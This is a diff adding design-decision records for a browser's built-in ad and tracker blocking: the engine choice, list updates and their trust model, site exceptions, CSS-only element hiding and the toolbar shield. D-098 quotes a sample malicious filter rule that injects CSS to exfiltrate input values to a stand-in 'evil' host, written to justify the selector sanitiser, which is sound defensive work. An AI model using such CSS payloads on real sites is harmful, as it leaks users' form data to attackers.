@@ -2941,3 +2941,187 @@ so "no network" has to be enforced around it, not assumed.
 
 **Not covered:** DNS prefetch and preconnect hints (untested), a renderer exploit that
 also escapes Chromium's sandbox, and Windows and Linux (untested).
+
+### D-095 — Ad and tracker blocking: the Ghostery engine core, matched in the request gate (2026-12-01)
+
+**Context:** D15 adds built-in ad and tracker blocking without extensions. Each tab
+session already has exactly one `webRequest.onBeforeRequest` listener, the request gate
+(D-060, D-078), and Electron allows only one per session.
+
+**Decision:**
+
+- **Engine:** `@ghostery/adblocker` 2.20.3 (`FiltersEngine`), the pure-JS core, pinned
+  exactly and bundled into main like every library (D-036), not its Electron adapter
+  (which installs its own `webRequest` listeners and injects scriptlets through a
+  preload). License MPL-2.0; its dependencies are MPL-2.0 (`@remusao/*`,
+  `@ghostery/url-parser`, `adblocker-content`, `adblocker-extended-selectors`) and MIT
+  (`tldts-core`, `tldts-experimental`), all with license files. It does no network I/O of
+  its own (its fetch helpers take an injected `fetch` and are never called). Chosen over
+  writing a matcher (years of list-syntax edge cases) and over Brave's Rust engine (a
+  native module per platform, against D-036's no-native-code bundle). Its notices are in
+  `THIRD_PARTY_NOTICES.md`, with a note on where MPL source is available.
+- **Prebuilt engine:** a Vite plugin (`scripts/vite/filter-engine.ts`) parses the bundled
+  lists at build time (after checking their sha256 against `lists.json`) and emits
+  `out/main/adblock/engine.bin`: a small container (`DNMFLTR1`, metadata JSON with the
+  list versions and the engine format version, then the serialized engine, whose own
+  checksum is verified on load). At startup main reads it and the profile's downloaded
+  copy, deserializes only the one with newer lists (falling back to the other).
+  Deserializing runs **on main and blocks it**: about 6 ms in Node and 76 ms in the app
+  for 5.3 MB, once at startup (while the first window loads; subresource requests that
+  arrive before it ends wait) and again after each list update, plus about 60 ms to
+  re-check a downloaded engine's rules (D-098). Parsing lists never happens on main
+  (updates parse in a utility process, D-096).
+- **Where it matches:** in the request gate's single `onBeforeRequest`, after the
+  `dainamo:` check and before the local network gate, so a blocked request costs no host
+  lookup and never prompts. About 2 µs per request (Node, 50,000 requests). Requests that
+  arrive before the first load ends wait for it; top-level navigations never wait.
+- **Never blocked**, before the lists are asked: top-level navigations (`mainFrame`: a
+  page on a listed host still opens); requests without an initiator (typed addresses,
+  bookmarks, favicons, list updates); a download the user asked a tab for from its
+  context menu (Save Image: Electron gives that request the page's origin and the type
+  `other`, so a request of type `other` for a URL the tab's download budget holds an
+  unexpired user grant for, D-028, is let through); `dainamo:` pages and
+  anything they load, and the PDF viewer's `chrome-extension:` requests; anything in a
+  tab showing a `dainamo:` page; non-web URLs. The browser UI, the import sandbox, the
+  list download partition and internal pages are other sessions without the gate.
+  Subframes and every subresource are matched. A `$redirect` rule counts as a block (no
+  replacement resources are shipped).
+- **Fails open:** a matcher error (logged once), or a blocker that throws (logged), blocks
+  nothing: the request goes on to the local network gate, which still runs and still
+  fails closed. Ad blocking is not a security boundary.
+
+**Not done:** per-request `$csp`, `$removeparam` and HTML filtering (`loadCSPFilters` and
+`enableHtmlFiltering` are off); no first-party detection beyond the engine's own
+(`tldts` public suffixes).
+
+### D-096 — EasyList and EasyPrivacy bundled; optional daily updates (2026-12-01)
+
+**Context:** blocking must work offline and without a backend (local-first). Lists go
+stale within weeks.
+
+**Decision:**
+
+- **Bundled:** `resources/filter-lists/easylist.txt` and `easyprivacy.txt` with
+  `lists.json` (version, rule count, sha256, fetch time), refreshed in the repository with
+  `npm run lists:update` (`scripts/update-filter-lists.ts`, same checks as the app). The
+  lists are dual licensed GPLv3 / CC BY-SA 3.0; Dainamo uses them under **CC BY-SA 3.0**,
+  attributed to "The EasyList authors (https://easylist.to/)" in
+  `THIRD_PARTY_NOTICES.md` and Settings. The serialized engine is an adaptation of the
+  lists under the same license.
+- **Updates** (Settings → Privacy, `adblock.updateLists`, **off by default**): at most one
+  check a day whatever its outcome (the time is stored before downloading), the first one
+  a minute after startup or 3 s after the switch is turned on. Each list is one GET to its
+  canonical https URL (`https://easylist.to/easylist/{easylist,easyprivacy}.txt`) through
+  `session.fetch` of an in-memory partition used for nothing else
+  (`dainamo-filter-lists`): no cookies or credentials (`credentials: 'omit'`), no cache,
+  redirects refused. What leaves the machine is what any HTTP client sends: the IP
+  address, a User-Agent and the request for the two files.
+- **Bounds:** 8 MB per list (declared length, then what arrives), 60 s timeout, fatal
+  UTF-8 decoding, then `checkList`: the `[Adblock Plus]` marker, the expected `! Title:`,
+  a sane `! Version:`, 1,000 to 500,000 rules. Lists with the versions already in use are
+  not parsed again.
+- **Parse off main:** a `utilityProcess` (`?modulePath`, its own import-free bundle,
+  build- and package-checked, forked with an empty environment) parses the lists and
+  returns the serialized engine (60 s timeout, killed after answering, and killed when
+  updates are turned off or the app quits). Main deserializes it, re-checks every rule
+  (D-098), writes it to `<userData>/adblock/engine.bin` with a temp file and rename, then
+  switches to it. Any failure keeps the current engine and logs a warning. A check
+  cancelled that way is not recorded as failed. The last check's time and outcome are read
+  at startup whatever the setting, so Settings shows them with updates off.
+- **Trust model:** the lists are trusted as far as their canonical source is: an https
+  GET to easylist.to (TLS-authenticated; no signature exists to check), plus the format
+  bounds above. The parser is memory-safe JavaScript (the Ghostery core) in a utility
+  process, which is **not an OS sandbox**: as D-087 recorded, a Node-enabled utility
+  process keeps the user's file access. D-087 moved import parsing (arbitrary user files,
+  hand-written parsers) into a sandboxed renderer; list parsing stays in the utility
+  process because its input is two text files from one authenticated source, the engine
+  needs no DOM, and the process gets no environment, no IPC beyond its one message port
+  and no file paths. What it returns is untrusted: main deserializes it itself (the
+  checksum inside the engine is computed by that process and proves only that the bytes
+  arrived intact) and accepts it only if every rule passes the checks the parser applies
+  (`engineIsSafe`). Deserialization is Ghostery's own code on main; a crafted engine that
+  exploits it would need a bug in that JavaScript, not in native code.
+- **Private windows** send no update requests of their own: there is one updater for the
+  app, and private sessions use the same engine.
+
+### D-097 — Site exceptions by host name; private windows keep theirs in memory (2026-12-01)
+
+**Decision:**
+
+- "Allow ads on this site" adds the tab page's **host name** (lowercase, without port or
+  trailing dot) to `adblock_exceptions` (**migration 011**: `site` primary key,
+  `added_at`; at most 5,000, oldest pruned). Host, not origin or registrable domain: it is
+  what the panel shows, it covers http and https, and `www.` and other subdomains are
+  separate decisions, like the per-site mute (D-067) but without its scheme.
+- An exception applies to every request of a tab whose page is on that host (the tab's
+  page decides, not the frame that asked; for a request without a tab, its initiator),
+  and turns element hiding off there. The tab reloads after the switch.
+- Exceptions are kept in memory and checked on every request; the profile's list is
+  written after. Private windows read the profile's exceptions and keep their own changes
+  in memory only, forgotten with the private session, like D-067's muted sites. A private
+  tab or request with no private session's exceptions (it should not happen) fails
+  closed: nothing is allowed and changes are refused, never the profile's list.
+- IPC: the browser UI names a tab of its own window; main reads the site from the tab, so
+  a renderer can never name a site. Settings lists and removes the profile's exceptions
+  (`isAdblockSite` validated, at most 255 characters).
+
+### D-098 — Element hiding with CSS only; no scriptlets (2026-12-01)
+
+**Decision:**
+
+- On `dom-ready` main inserts the page's hostname rules and the lists' unkeyed generic
+  rules with `webContents.insertCSS(css, { cssOrigin: 'user' })`, main frame only.
+- On `dom-ready` and `did-finish-load`, a read-only script in isolated world 1095 collects
+  at most 2,000 class names, ids and link targets (of at most 20,000 elements); main
+  validates the answer and inserts the generic rules keyed by them. Nothing is written to
+  the page and no page script sees the collector.
+- **Never run:** scriptlets (`+js(...)`) and any other list-supplied JavaScript
+  (`getInjectionRules: false`), extended (procedural) selectors (`loadExtendedSelectors`
+  off), HTML filtering and `$csp` rules. A list update can therefore change what is
+  hidden and blocked, but cannot run code in pages.
+- **No list-supplied CSS:** Ghostery copies a rule's text into CSS as written, and its
+  CSS validation does nothing without a DOM, so a rule such as
+  `body:style(color:red } input[value^="a"]{background:url(https://evil/a)} x{y:z)` or the
+  selector `a{} input[value^=b]{background:url(…)} b` would inject arbitrary CSS
+  (attribute-selector exfiltration, restyling). So `:style()` rules (custom styles) are
+  dropped, and a selector is kept only if it has no `{`, `}`, `;`, `@`, `<`, `/` (outside
+  quotes), backslash, control character or `-->`, has balanced `()`, `[]` and quotes, and
+  is at most 2,048 characters (`isSafeSelector`). Main builds the CSS itself from those
+  selectors, 1,024 per rule, each rule ending in `{ display: none !important; }`, and
+  checks every selector again there. Of the bundled lists' 24,632 cosmetic rules, 223 are
+  dropped (4 custom styles; most others are backslash-escaped selectors).
+- **Bounded regular expressions:** list `/…/` network rules run on main for every request,
+  so a regex with catastrophic backtracking could stall it. A regex is kept only if it is
+  at most 256 characters, has no backreference (`\1`, `\k<…>`) and no quantified group
+  whose content repeats or alternates (`(a+)+`, `(a|aa)*`, `(a?){20}`), and at most 1,000
+  are kept (`isSafeRegexSource`; the bundled lists have 26, none dropped).
+- **Where it is checked:** the same rules (`buildEngine`, `engine-file.ts`) at build time,
+  in the parser process, by main for every downloaded engine (`engineIsSafe`, about 60 ms,
+  before it is stored) and by `verify-build.ts` for the bundled engine.
+- Not done: subframes get no element hiding, and content added after the load is hidden
+  only by the rules already inserted.
+
+### D-099 — The shield: per-tab counts, a bar for its panel, e2e overrides (2026-12-01)
+
+**Decision:**
+
+- **Count:** requests blocked per tab webContents, sent to the browser UI at most every
+  150 ms (`adblock:tab-state-changed`). It follows the committed page: from a tab's
+  top-level response that is not a redirect (`onHeadersReceived`, before the commit), blocks
+  are kept apart; on `did-navigate` they become the new page's count, and if loading stops
+  without a commit (a download, a 204, an error) they go back to the page still shown.
+  So blocks from the old page's unload and the new page's first requests are both
+  counted for the right page. Same-document navigations do not reset it.
+- **Shield:** a toolbar button after the address bar on web pages only (status `on`,
+  `allowed`, `off`), with the count as a badge. Its panel is a bar between the toolbar and
+  the page (native views paint over DOM popovers, D-020) with the count, "Block on
+  <site>" (off = "Allow ads on this site") and a link to Settings → Privacy. It closes on
+  Escape, its close button, a tab switch or a navigation.
+- **Settings → Privacy → Ads and trackers:** the master switch (`adblock.enabled`,
+  default on), the update switch with the lists and versions in use and the last check,
+  and the sites where ads are allowed, each removable.
+- **e2e overrides** (unpackaged builds only, like `DAINAMO_E2E_PUBLIC_ORIGINS`):
+  `DAINAMO_E2E_FILTER_RULES` (at most 16 KB of rules the engine is built from instead of
+  the bundled one; updates are off then) and `DAINAMO_E2E_FILTER_LIST_URLS` (both lists'
+  update URLs on `http://127.0.0.1:<port>/`; lists need only 10 rules then). The packaged
+  smoke test sets both and checks that the bundled engine still loads.
